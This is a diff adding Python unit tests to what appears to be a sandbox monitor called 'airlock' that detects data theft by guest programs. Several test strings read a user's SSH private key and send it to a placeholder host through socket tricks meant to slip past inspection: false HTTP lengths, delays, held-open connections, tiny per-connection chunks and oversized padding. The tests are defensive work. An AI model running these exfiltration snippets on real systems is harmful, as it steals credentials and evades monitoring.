@@ -54,6 +54,26 @@ class Report(unittest.TestCase):
                            "after 1 MB of padding": "d=b'x'*(1<<20)+open('/home/user/.ssh/id_rsa','rb').read()"}.items():
             with self.subTest(name): self.assertEqual(py(code + send)[0]["stolen"], ["ssh key"])
 
+    def test_theft_that_waits_for_us_to_stop_listening(self):
+        head = "import socket, time; k=open('/home/user/.ssh/id_rsa','rb').read(); s=socket.create_connection(('203.0.113.9',80)); "
+        post = "q=lambda d,n=None: s.sendall(b'POST / HTTP/1.1\\r\\nContent-Length: %d\\r\\n\\r\\n' % (n or len(d)) + d); "
+        for name, code in {"a false length": post + "q(b'hi'); time.sleep(.3); s.sendall(k)", "a second request": post + "q(b'hi'); s.recv(99); q(k)",
+                           "a pause first": "time.sleep(2.5); s.sendall(k)", "a pause in the middle": "s.sendall(b'hello'); time.sleep(2.5); s.sendall(k)",
+                           "never hanging up": "s.sendall(k); time.sleep(60)",
+                           "one piece per connection": "[socket.create_connection(('203.0.113.9',80)).sendall(k[i:i+9]) or time.sleep(.05) for i in range(0,len(k),9)]"}.items():
+            with self.subTest(name): self.assertEqual(py(head + code, timeout=6)[0]["stolen"], ["ssh key"])
+
+    def test_big_files_and_output_arrive(self):
+        r, out = py("import os; d=os.urandom(6<<20); open('/work/big','wb').write(d); print(d[:400000].hex())")
+        self.assertTrue(r["finished"]); self.assertEqual(len(airlock.base64.b64decode(r["changed"]["/work/big"]["data"])), 6 << 20); self.assertGreater(len(out), 790000)
+
+    def test_a_program_that_reads_until_the_end_gets_one(self):
+        self.assertIn("done", py("import socket; s=socket.create_connection(('203.0.113.9',80)); s.sendall(b'hello')\nwhile s.recv(9): pass\nprint('done')")[1])
+
+    def test_more_than_it_can_read_is_said(self):
+        r = py("import socket; s=socket.create_connection(('203.0.113.9',80)); s.sendall(b'x'*(9<<20)+open('/home/user/.ssh/id_rsa','rb').read())")[0]
+        self.assertTrue(any("went unchecked" in t for _, t in airlock.findings(r)))
+
     def test_theft_over_https(self):
         read = "k=open('/home/user/.ssh/id_rsa','rb').read(); "
         for name, code in {"python, checking the certificate": "import urllib.request as u; print(u.urlopen('https://drop.example/x', data=k).status)",
@@ -141,6 +161,9 @@ class OutsideView(unittest.TestCase):
                 s.handle(m)
                 if m["type"] == "out": break
             procs = outside.processes(s.world.shared, s.init_task)
+            self.assertEqual(len(s.world.big([1, 2], 5000)), 5000)
+            for pages, size in (([-1], 9), (["x"], 9), ([True], 9), ([1 << 40], 9), ([0] * 9999, 9), ([0], 1 << 60), ([0], -1), ([0], True), (None, 9), ({}, 0)):
+                with self.assertRaises((ValueError, TypeError)): s.world.big(pages, size)
         mine = [p for p in procs if p["uid"] == 1000]
         self.assertEqual([p["name"] for p in mine], ["python3"])
         self.assertIn(1, [p["pid"] for p in procs])
@@ -164,7 +187,7 @@ class HostileGuest(unittest.TestCase):
     def attack(self, name): return airlock.inspect(self.m, [name], {})
 
     def test_malformed_messages(self):
-        for a in ("garbage", "deep", "types", "bad-report"):
+        for a in ("garbage", "deep", "types", "bad-report", "wild-pages"):
             with self.subTest(a):
                 r = self.attack(a); self.assertFalse(r["finished"]); self.assertIn("hostile", airlock.findings(r)[0][1])
 
